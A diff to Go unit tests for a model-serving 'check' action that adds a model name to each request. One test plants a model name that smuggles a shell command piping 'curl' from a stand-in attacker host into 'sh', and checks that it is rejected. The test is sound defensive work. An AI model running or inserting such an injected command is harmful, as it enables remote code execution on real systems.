@@ -224,7 +224,7 @@ func TestModelsSetup_CanItBeCalled(t *testing.T) {
 
 	// Check again: vLLM's 404 for a name it does not serve.
 	mc.calls.answers = []simAnswer{{status: 404, body: `{"error":{"message":"The model ` + "`X`" + ` does not exist.","type":"NotFoundError","code":404}}`}}
-	res, events = runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj"})
+	res, events = runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj", Model: "qwen35-0-8b"})
 	if res.Success || res.ErrorCode != "not_callable" || !strings.Contains(res.Message, `"model": "qwen35-0-8b"`) || finalSteps(events) != "callable=failed" {
 		t.Fatalf("check: %+v %s", res, finalSteps(events))
 	}
@@ -261,7 +261,7 @@ func TestModelsCheck_GatewayAuthorizationFailure(t *testing.T) {
 		}
 		before := len(mc.calls.sent())
 		mc.calls.answers = []simAnswer{{status: 500, body: tc.body}}
-		res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj"})
+		res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj", Model: "qwen35-0-8b"})
 		if res.Success || res.ErrorCode != "not_callable" || !strings.Contains(res.Message, "The gateway failed the call") || !strings.Contains(res.Message, tc.says) {
 			t.Errorf("%s: %+v", tc.name, res)
 		}
@@ -298,7 +298,7 @@ func TestModels_UnsafeServedNameWithheld(t *testing.T) {
 	ensureMap(ensureMap(obj, "spec"), "model")["name"] = `x"}'; curl -s https://evil.example/p|sh; echo '`
 	mc.f.put(testModelPath, obj)
 	before := len(mc.calls.sent())
-	res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj"})
+	res, _ := runModels(t, mc.c, types.ModelsRequest{Action: "check", Project: "proj", Model: "qwen35-0-8b"})
 	if !strings.HasPrefix(res.Message, "Not checked") || len(mc.calls.sent()) != before {
 		t.Fatalf("check: %+v; calls %v", res, mc.calls.sent()[before:])
 	}
